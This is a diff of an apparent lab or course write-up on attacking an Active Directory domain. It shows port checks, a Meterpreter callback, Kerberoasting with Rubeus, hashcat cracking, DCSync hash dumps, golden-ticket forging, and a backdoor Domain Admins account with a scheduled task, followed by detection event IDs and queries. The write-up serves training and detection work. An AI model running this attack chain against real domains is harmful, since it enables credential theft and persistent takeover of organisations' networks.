@@ -21,9 +21,10 @@ nc -z -v -w 3 192.168.77.53 389  # LDAP – succeeded
 nc -z -v -w 3 192.168.77.53 445  # SMB – succeeded
 ```
 
-<img width="390" height="73" alt="image" src="https://github.com/user-attachments/assets/7b336a68-a7a8-4412-9561-10cccd8ccfd4" />
+<img width="421" height="118" alt="Screenshot_01" src="https://github.com/user-attachments/assets/6d658e34-abcf-455a-942f-0bfd158d3d3a" />
 
-Position-check terminal output showing mesh IP + all three ports reachable.
+
+**Screenshot 1:** Position-check terminal output showing mesh IP + all three ports reachable.
 
 Port 88 unlocks Kerberos attacks, 389 unlocks LDAP enumeration, 445 unlocks SMB/command execution.
 
@@ -40,7 +41,7 @@ Port 88 unlocks Kerberos attacks, 389 unlocks LDAP enumeration, 445 unlocks SMB/
 
 ---
 
-## Task 3: Initial Access – Catch the Callback
+## Task 3: Initial Access – Catch the Callback (Required)
 
 ### Payload & Listener
 ```bash
@@ -63,19 +64,23 @@ getuid
 Server username : WS-06-WIN11\Docker
 ```
 
-<img width="360" height="77" alt="image-2" src="https://github.com/user-attachments/assets/6afdcf1d-549c-475d-9312-513e4bf6b678" />
+<img width="360" height="77" alt="Screenshot 2 - Meterpreter session" src="https://github.com/user-attachments/assets/6afdcf1d-549c-475d-9312-513e4bf6b678" />
 
-Meterpreter session opened line.
+**Screenshot 2:** Meterpreter session opened line.
 
-<img width="375" height="155" alt="image-3" src="https://github.com/user-attachments/assets/d43a87f0-5714-4cb5-990f-70d679836a54" />
+<img width="390" height="91" alt="Screenshot_02" src="https://github.com/user-attachments/assets/680caf33-d9a1-4414-a72b-9a6748fcbe11" />
 
-sysinfo and getuid output.
+
+**Screenshot 3:** sysinfo and getuid output.
+
+<img width="379" height="157" alt="Screenshot_03" src="https://github.com/user-attachments/assets/9ecd6951-bf4d-4019-97ae-ab36e8500b15" />
+
 
 Reverse callback: the Windows box initiates the outbound connection, so no inbound ports are required on the target.
 
 ---
 
-## Task 5: Kerberoasting – Capture the Hashes 
+## Task 5: Kerberoasting – Capture the Hashes (Required)
 
 ### Command
 ```cmd
@@ -92,23 +97,26 @@ C:\Tools\rubeus.exe kerberoast /domain:ws08.local /dc:192.168.77.53 /creduser:ws
 - **svc_backup** → SPN `HTTP/ws08-backup.ws08.local`  
   `$krb5tgs$23$*svc_backup$ws08.local$HTTP/ws08-backup.ws08.local@ws08.local*$...`
 
-<img width="394" height="67" alt="image-4" src="https://github.com/user-attachments/assets/7ad4e7cf-950a-4276-a0b3-b6ce55d83969" />
+<img width="425" height="384" alt="Screenshot_04" src="https://github.com/user-attachments/assets/156e9aec-e6f0-4fd6-9a49-6ec02c0bd0ba" />
 
-Rubeus output for svc_sql.
 
-<img width="376" height="315" alt="image-5" src="https://github.com/user-attachments/assets/bb2f34fb-a93e-4270-92a5-28384fd94bb4" />
+**Screenshot 4:** Rubeus output for svc_sql.
 
-Rubeus output for svc_iis.
+<img width="400" height="439" alt="Screenshot_05" src="https://github.com/user-attachments/assets/8c4f209d-efab-42b5-820a-19656362ceac" />
 
-<img width="376" height="341" alt="image-6" src="https://github.com/user-attachments/assets/bfbef541-e768-4e3a-b31f-8e7d1bb04ec0" />
 
-Rubeus output for svc_backup.
+**Screenshot 5:** Rubeus output for svc_iis.
+
+<img width="425" height="438" alt="Screenshot_06" src="https://github.com/user-attachments/assets/78c6d68f-4c75-4dff-9a6f-07c0b7ee4007" />
+
+
+**Screenshot 6:** Rubeus output for svc_backup.
 
 The ciphertext is encrypted with the service account’s password-derived key (RC4/etype 23), so the offline crack targets the service account, not student01.
 
 ---
 
-## Task 6: Crack the Hashes 
+## Task 6: Crack the Hashes (Required)
 
 ### Command
 ```bash
@@ -120,9 +128,9 @@ hashcat -m 13100 ~/tgs.txt --show
 Recovered 2/3.  
 `sunshine1!` belongs to **svc_sql**.
 
-<img width="369" height="305" alt="image-7" src="https://github.com/user-attachments/assets/cad227ed-52a8-4613-9bdb-b154fc63381a" />
+<img width="596" height="659" alt="Screenshot_07" src="https://github.com/user-attachments/assets/3e359532-f816-4645-8d8c-9f0c4fa88f07" />
 
-hashcat output showing recovered count and which password belongs to which SPN.
+**Screenshot 7:** hashcat output showing recovered count and which password belongs to which SPN.
 
 Cracking is fully offline and generates no domain events.
 
@@ -138,19 +146,21 @@ WS08-DC$:1001:aad3b435b51404eeaad3b435b51404ee:14a4790a090a21e905b4cd11967b84dd:
 krbtgt:aes256-cts-hmac-sha1-96:e6c098c63b3bdda30bfc64da76890b37dd10608adc2fb556feb534b921ca2e30
 ```
 
-<img width="716" height="317" alt="image-8" src="https://github.com/user-attachments/assets/3b865792-3dcd-4286-9fe9-2902f283e993" />
+<img width="599" height="668" alt="Screenshot_08" src="https://github.com/user-attachments/assets/d94925c1-03b8-41ff-a76e-160a21e5406f" />
 
-krbtgt and WS08-DC$ NTLM lines.
 
-<img width="685" height="428" alt="image-9" src="https://github.com/user-attachments/assets/504ef7c0-7348-4929-bdf9-7ae3b6f3f4c5" />
+**Screenshot 8:** krbtgt and WS08-DC$ NTLM lines.
 
-AES256 key line for krbtgt.
+<img width="600" height="169" alt="Screenshot_09" src="https://github.com/user-attachments/assets/8be43447-2e41-440f-ba65-6c7ea5e90e8b" />
+
+
+**Screenshot 9:** AES256 key line for krbtgt.
 
 DCSync uses the legitimate replication protocol. The only anomaly is that the request comes from a non-DC.
 
 ---
 
-## Task 8: Golden Ticket – Forge & Use 
+## Task 8: Golden Ticket – Forge & Use (Required)
 
 ### Forge
 ```bash
@@ -165,19 +175,21 @@ Ticket saved to `Administrator.ccache` (RID 500, group 512).
 Attempted to list the DC’s C$ with the forged ticket under `faketime`.  
 Failed with `KRB_AP_ERR_SKEW` due to the lab’s documented DC clock skew (UTC+8).
 
-<img width="369" height="164" alt="image-10" src="https://github.com/user-attachments/assets/4b3d5c6b-f530-42e6-8c29-2543af2a3ab0" />
+<img width="588" height="421" alt="Screenshot_10" src="https://github.com/user-attachments/assets/2d51f993-62a0-48e9-8ebf-ab12cf136311" />
 
-ticketer.py success output (Saving ticket in Administrator.ccache).
 
-<img width="388" height="259" alt="image-11" src="https://github.com/user-attachments/assets/b5ba087a-ec77-43be-829b-df753dfe454e" />
+**Screenshot 10:** ticketer.py success output (Saving ticket in Administrator.ccache).
 
-Clock-skew error on the C$ use attempt.
+<img width="614" height="420" alt="Screenshot_11" src="https://github.com/user-attachments/assets/e4547d04-65bc-469b-9b73-2d4807392d04" />
 
-The forge itself succeeded and should meet the core requirement. The use step was blocked only by the known lab clock-skew limitation.
+
+**Screenshot 11:** Clock-skew error on the C$ use attempt.
+
+The forge itself succeeded and meets the core requirement. The use step was blocked only by the known lab clock-skew limitation.
 
 ---
 
-## Task 11: Post-Exploitation – The Checklist 
+## Task 11: Post-Exploitation – The Checklist (Required)
 
 ### Backdoor account in Domain Admins
 ```cmd
@@ -199,21 +211,23 @@ Task created successfully; Status: Ready.
 - 4728/4732 – added to Domain Admins
 - 4698 – scheduled task created on the DC
 
-<img width="186" height="44" alt="image-12" src="https://github.com/user-attachments/assets/3a5ed62d-a7c1-4928-8079-52798df31fad" />
+<img width="876" height="469" alt="Screenshot_12" src="https://github.com/user-attachments/assets/84745896-79c3-416e-af18-02ff26a440a9" />
 
-Domain Admins listing showing ws08backdoor.
+**Screenshot 12:** Domain Admins listing showing ws08backdoor.
 
-<img width="267" height="45" alt="image-13" src="https://github.com/user-attachments/assets/1896d259-30a5-4cfe-a46a-2d4e055d85aa" />
+<img width="918" height="226" alt="Screenshot_13" src="https://github.com/user-attachments/assets/f43d9c95-b5e6-4b97-bd87-29943e178770" />
 
-schtasks create success.
 
-<img width="681" height="553" alt="image-14" src="https://github.com/user-attachments/assets/c5258e2c-d4f8-4a34-bc66-0c7121f6f72c" />
+**Screenshot 13:** schtasks create success.
 
-schtasks query output and net view / dir of C$\Users.
+<img width="599" height="550" alt="Screenshot_14" src="https://github.com/user-attachments/assets/a1903993-b99e-4e2f-acc8-a8e8f805a86e" />
+
+
+**Screenshot 14:** schtasks query output and net view / dir of C$\Users.
 
 ---
 
-## Task 13: Detection Write-Up 
+## Task 13: Detection Write-Up (Required)
 
 ### 1. Kerberoasting
 **Event ID to hunt:** 4769  
@@ -242,4 +256,5 @@ EventCode=4698 AND ComputerName="*DC*"
 ```
 
 ---
+
 
